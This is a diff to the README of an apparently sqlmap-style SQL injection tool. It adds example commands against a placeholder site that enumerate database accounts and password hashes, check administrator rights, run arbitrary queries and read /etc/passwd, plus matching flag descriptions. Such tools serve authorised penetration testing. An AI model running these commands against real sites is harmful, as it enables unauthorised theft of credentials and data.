@@ -80,6 +80,9 @@ seep -tables -D shop "https://target.example/item?id=1"
 seep -columns -D shop -T users "https://target.example/item?id=1"
 seep -dump -D shop -T users -C username,password -limit 50 "https://target.example/item?id=1"
 seep -dump -D shop -T users -channel boolean "https://target.example/item?id=1"
+seep -is-dba -users -passwords "https://target.example/item?id=1"
+seep -sql-query "current_user" "https://target.example/item?id=1"
+seep -file-read /etc/passwd "https://target.example/item?id=1"
 ```
 
 The engine (MySQL/MariaDB, PostgreSQL, Microsoft SQL Server, Oracle or SQLite) is
@@ -98,9 +101,13 @@ current one.
 | `-dbs` | Enumerate database names |
 | `-tables` | Enumerate tables (scope with `-D`) |
 | `-columns` | Enumerate columns (needs `-D` and `-T`) |
-| `-dump` | Dump rows (needs `-T`, optional `-C`, bounded by `-limit`) |
+| `-dump` | Dump rows (needs `-T`, optional `-C`, bounded by `-start`/`-limit`) |
+| `-users` / `-passwords` | Enumerate database accounts / password hashes |
+| `-is-dba` | Report whether the current user is an administrator |
+| `-sql-query` | Extract the scalar result of one SQL expression |
+| `-file-read` | Read a server-side file through the injection |
 | `-D` / `-T` / `-C` | Database, table, comma-separated columns |
-| `-limit` | Maximum rows to dump (0 means all) |
+| `-start` / `-limit` | First row offset / maximum rows to dump (0 means all) |
 | `-channel` | Force a channel: `union`, `error`, `boolean` or `time` |
 
 ### Options
